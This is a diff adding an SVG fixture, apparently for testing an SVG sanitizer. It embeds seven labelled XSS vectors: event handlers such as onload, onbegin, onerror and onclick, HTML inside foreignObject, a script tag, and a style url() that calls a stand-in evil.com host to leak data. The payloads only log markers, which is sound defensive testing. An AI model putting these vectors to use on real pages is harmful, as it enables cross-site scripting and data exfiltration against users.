@@ -1,0 +1,30 @@
+<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 200 200" onload="console.log('XSS-onload')">
+  <!-- 正常内容：应该正常显示 -->
+  <rect x="10" y="10" width="180" height="180" rx="10" fill="#e8e8ff" stroke="#6644cc" stroke-width="2"/>
+  <text x="100" y="105" text-anchor="middle" font-size="14" fill="#333">SVG Sanitizer Test</text>
+
+  <!-- 攻击向量1：animate onbegin -->
+  <animate attributeName="opacity" from="1" to="1" dur="0.1s" onbegin="console.log('XSS-animate-onbegin')"/>
+
+  <!-- 攻击向量2：set onbegin -->
+  <set attributeName="fill" to="red" begin="0s" onbegin="console.log('XSS-set-onbegin')"/>
+
+  <!-- 攻击向量3：image onerror -->
+  <image href="x" onerror="console.log('XSS-image-onerror')" width="1" height="1"/>
+
+  <!-- 攻击向量4：foreignObject 嵌入 HTML -->
+  <foreignObject x="0" y="0" width="200" height="200">
+    <body xmlns="http://www.w3.org/1999/xhtml">
+      <img src="x" onerror="console.log('XSS-foreignObject')"/>
+    </body>
+  </foreignObject>
+
+  <!-- 攻击向量5：rect onclick -->
+  <rect x="50" y="140" width="100" height="30" fill="#aaf" onclick="console.log('XSS-onclick')"/>
+
+  <!-- 攻击向量6：style url() 外泄 -->
+  <rect x="0" y="0" width="1" height="1" style="background:url(https://evil.com/track?leak=1)"/>
+
+  <!-- 攻击向量7：script 标签 -->
+  <script>console.log('XSS-script')</script>
+</svg>
